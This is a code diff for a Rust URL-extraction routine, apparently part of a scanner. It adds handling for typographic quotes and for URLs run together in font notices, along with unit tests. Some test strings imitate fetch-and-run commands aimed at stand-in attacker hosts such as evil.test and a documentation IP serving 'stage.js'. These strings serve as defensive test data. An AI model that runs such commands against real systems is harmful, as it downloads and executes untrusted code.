@@ -48,15 +48,37 @@ pub(super) fn extract_urls(text: &str) -> impl Iterator<Item = &str> {
                 rest = &cand[4..];
                 continue;
             }
+            // Typographic quotes close a URL as plain ones do: prose and
+            // chat-pasted commands wrap one in “…” or ‘…’, and none of them
+            // can appear in a URL unescaped.
             let end = cand
                 .find(|c: char| {
                     c.is_whitespace()
                         || matches!(
                             c,
-                            '"' | '\'' | '|' | ';' | '`' | '<' | '>' | '(' | ')' | ','
+                            '"' | '\''
+                                | '|'
+                                | ';'
+                                | '`'
+                                | '<'
+                                | '>'
+                                | '('
+                                | ')'
+                                | ','
+                                | '\u{2018}'
+                                | '\u{2019}'
+                                | '\u{201a}'
+                                | '\u{201c}'
+                                | '\u{201d}'
+                                | '\u{201e}'
+                                | '\u{00ab}'
+                                | '\u{00bb}'
+                                | '\u{2039}'
+                                | '\u{203a}'
                         )
                 })
                 .unwrap_or(cand.len());
+            let end = unglued_end(&cand[..end]);
             rest = &cand[end..];
             let Some(url) = untemplated(&cand[..end]) else {
                 continue;
@@ -69,6 +91,46 @@ pub(super) fn extract_urls(text: &str) -> impl Iterator<Item = &str> {
             return Some(url.trim_end_matches(['\\', '#', '.', ',', ';', ':', '!', '?']));
         }
     })
+}
+
+/// Where a URL run together with the text after it really ends. Font
+/// notices and binary metadata join strings with no separator
+/// (`http://www.klim.co.nzhttp://www.klim.co.nzDomaine`), so:
+///
+/// - a second scheme where the host should end starts the next URL: a host
+///   cannot hold `http:` followed by `//`;
+/// - a capitalised word glued to a lowercase top-level domain starts the
+///   next word (`.comProdukt`): no top-level domain is spelled that way, and
+///   a mixed-case one such as `.cOm` is left alone, since DNS ignores case.
+fn unglued_end(url: &str) -> usize {
+    let Some(host_start) = url.find("://").map(|i| i + 3) else {
+        return url.len();
+    };
+    let authority_end = url[host_start..]
+        .find(['/', '?', '#'])
+        .map_or(url.len(), |i| host_start + i);
+    let authority = &url.as_bytes()[host_start..authority_end];
+    let next_scheme = ["https:", "http:"].into_iter().find(|scheme| {
+        url[authority_end..].starts_with("//")
+            && authority.len() > scheme.len()
+            && authority[authority.len() - scheme.len()..].eq_ignore_ascii_case(scheme.as_bytes())
+    });
+    let (end, host_end) = match next_scheme {
+        Some(scheme) => (authority_end - scheme.len(), authority_end - scheme.len()),
+        None => (url.len(), authority_end),
+    };
+    let host = &url[host_start..host_end];
+    if let Some(dot) = host.rfind('.') {
+        let label = &host.as_bytes()[dot + 1..];
+        let tld = label.iter().take_while(|b| b.is_ascii_lowercase()).count();
+        if tld >= 2
+            && label.get(tld).is_some_and(u8::is_ascii_uppercase)
+            && label.get(tld + 1).is_some_and(u8::is_ascii_lowercase)
+        {
+            return host_start + dot + 1 + tld;
+        }
+    }
+    end
 }
 
 /// `url` cut to what it names before a template takes over, or `None` when
@@ -761,6 +823,51 @@ xinput test device
                 "https://evil.test/c",
             ]
         );
+    }
+
+    /// A URL quoted with typographic quotes, as prose and chat-pasted commands
+    /// write it, ends at the closing quote.
+    #[test]
+    fn a_typographic_quote_ends_a_url() {
+        let text = "fetch(\u{201c}http://198.51.100.7/18/stage.js\u{201d}) \
+            run \u{2018}https://evil.test/a.sh\u{2019} or \u{00ab}https://evil.test/b\u{00bb}";
+        assert_eq!(
+            extract_urls(text).collect::<Vec<_>>(),
+            [
+                "http://198.51.100.7/18/stage.js",
+                "https://evil.test/a.sh",
+                "https://evil.test/b",
+            ]
+        );
+    }
+
+    /// Font notices run their vendor URLs together with no separator: a
+    /// second scheme where the host ends starts the next URL, and a
+    /// capitalised word glued to the top-level domain is not part of it.
+    /// A URL inside a path or query, a mixed-case domain and a path's own
+    /// capitals are left whole.
+    #[test]
+    fn urls_run_together_are_parted() {
+        let notice = "Copyright Commercial Type http://commercialtype.comhttp://www.christianschwartz.comProdukt \
+            Klim http://www.klim.co.nzhttp://www.klim.co.nzDomaine";
+        assert_eq!(
+            extract_urls(notice).collect::<Vec<_>>(),
+            [
+                "http://commercialtype.com",
+                "http://www.christianschwartz.com",
+                "http://www.klim.co.nz",
+                "http://www.klim.co.nz",
+            ]
+        );
+        for whole in [
+            "https://web.archive.org/web/2020/http://example.com/a",
+            "https://example.com/r?to=https://evil.test/x",
+            "http://evil.cOm/payload",
+            "https://GitHub.com/Org/Repo",
+            "http://192.0.2.7:8080/Stage",
+        ] {
+            assert_eq!(extract_urls(whole).collect::<Vec<_>>(), [whole]);
+        }
     }
 
     /// Only the *trailing* run goes: a yarn `resolved` fragment carries the
